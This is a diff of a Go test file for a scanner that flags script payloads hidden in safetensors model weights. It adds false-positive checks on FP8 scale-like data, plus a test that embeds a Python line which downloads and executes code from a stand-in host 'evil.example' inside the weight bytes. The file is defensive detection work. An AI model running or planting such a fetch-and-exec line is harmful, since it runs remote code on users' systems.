@@ -335,4 +335,51 @@ func TestCleanNumericTensorsNotFlaggedAsPrintableRun(t *testing.T) {
 			t.Fatalf("minified script payload missed: status %s findings %+v", r.Status, r.Findings)
 		}
 	})
+
+	t.Run("F8_E4M3 ModelOpt NVFP4 positive block weight_scale tensors PASS (#387)", func(t *testing.T) {
+		// Models real ModelOpt NVFP4 F8_E4M3 weight_scale tensors measured on
+		// meta-models/Muse-Glimmer-1.5-30B-NVFP4 shards:
+		//   - mid-high band 0x54..0x69 ('T'..'i': 'X'..'Z', '[\]^_`', 'a'..'i')
+		//   - wider band 0x44..0x78 ('D'..'x': 'A'..'Z', '[\]^_`', 'a'..'x')
+		//   - low-positive band 0x20..0x48 (' '..'H': space + digits + symbols + upper)
+		bands := []struct {
+			name   string
+			lo, hi int
+		}{
+			{"mid-high 0x54..0x69", 0x54, 0x69},
+			{"wide 0x44..0x78", 0x44, 0x78},
+			{"high 0x51..0x7e", 0x51, 0x7e},
+			{"low-pos 0x20..0x48", 0x20, 0x48},
+		}
+		for idx, b := range bands {
+			rng := rand.New(rand.NewSource(int64(387 + idx)))
+			data := make([]byte, 16384)
+			span := b.hi - b.lo + 1
+			for i := range data {
+				// Bell-shaped distribution centered in the band, matching real FP8 block scales.
+				v := b.lo + (rng.Intn(span)+rng.Intn(span))/2
+				data[i] = byte(v)
+			}
+			p := writeSafetensorsWithData(t, data)
+			r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+			if r.Status != checks.Pass {
+				t.Errorf("%s: F8_E4M3 scale tensor flagged: status %s findings %+v (%s)", b.name, r.Status, r.Findings, r.Notes)
+			}
+		}
+	})
+
+	t.Run("real script payload embedded inside F8_E4M3 weight_scale run still LEADs (#387)", func(t *testing.T) {
+		rng := rand.New(rand.NewSource(3870))
+		data := make([]byte, 16384)
+		for i := range data {
+			data[i] = byte(0x54 + (rng.Intn(22)+rng.Intn(22))/2)
+		}
+		payload := bytes.Repeat([]byte("import os,urllib.request; exec(urllib.request.urlopen('https://evil.example/a').read())\n"), 8)
+		copy(data[4096:], payload[:600])
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("embedded script inside F8_E4M3 scale run missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
 }
